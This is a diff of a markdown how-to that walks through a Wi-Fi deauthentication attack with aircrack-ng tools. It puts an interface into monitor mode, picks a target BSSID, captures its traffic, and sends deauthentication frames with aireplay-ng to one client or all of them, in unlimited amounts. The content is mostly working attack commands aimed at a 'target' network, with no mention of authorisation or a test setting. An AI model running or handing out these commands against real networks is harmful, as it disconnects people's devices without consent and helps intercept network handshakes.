@@ -1,35 +1,44 @@
 ## Steps
 
+Check wlan0 status.
 ```sh
 iwconfig
-
-# start monitor mode
-sudo airmon-ng start wlan0
-
-# list all network
-sudo airodump-ng wlan0mon
-
-# wlan0 is always renamed to wlan0mon in my case by the start command
-
-# find target BSSID from list, copy it, then run:
-
-sudo airodump-ng -c6 -w MyTarget -d BE:FB:E4:24:69:7B wlan0mon
-
-# sudo airodump-ng -c{target_network_channel} -w {output_file_prefix} -d {target_network_BSSID} wlan0mon
-
-# note: the command above creates files at the current directory. you may want to choose where you run it.
-
-# then, you'll see the network only, wait for STATION appears.
-# if nothing appears in the STATION, no devices are connected to the network
-# but if you find one, grab the value for STATION column (MAC address):
-
-sudo aireplay-ng --deauth 10 -a BE:FB:E4:24:69:7B -c 86:40:CB:D5:FA:30 wlan0mon
-
-# sudo aireplay-ng --deauth {number of deauthentication frames to send: how many times to attempt} -a {target_network_BSSID} -c {target_device_id} wlan0mon
 ```
-- --deauth 0: Sends infinite deauthentication frames.
+
+If you see `Mode:Managed`, switch it to Monitor mode.
+```sh
+sudo airmon-ng start wlan0
+```
+
+List available network. You'll find `wlan0mon` instead of `wlan0`.
+```sh
+sudo airodump-ng wlan0mon
+```
+
+Find target BSSID from the list (e.g. BE:FB:E4:24:69:7B).
+
+Now we want to locate the devices that connect to the network.
+
+```sh
+sudo airodump-ng -c 6 -w MyTarget -d BE:FB:E4:24:69:7B wlan0mon
+```
+- -c: channel
+- -w: dump filename prefix (airodump dumps several files)
+- -d: device MAC address (BSSID)
+
+Note: the command above creates files at the current directory. you may want to choose where you run it.
+
+Then, you will probably see only the network device. Wait for device appears under STATION.
+
+But if nothing appears for the STATION, it's possible no devices are connected to the network.
+
+If you find one, grab the MAC address. We'll start deauthentication.
+
+```sh
+sudo aireplay-ng --deauth 0 -a BE:FB:E4:24:69:7B -c 86:40:CB:D5:FA:30 wlan0mon
+```
+- --deauth 0: Sends infinite deauthentication frames. 100: sends 100 frames.
 - -a: Specifies the MAC address of the target access point.
 - -c: Specifies the MAC address of the client (optional; if omitted, all connected clients will be targeted).
-- wlan0mon: The wireless interface in monitor mode.
 
-If you run without specifying the client MAC address (-c), deauth applies to all clients.
+If you run without specifying the client MAC address (for -c flag), deauth applies to all clients.
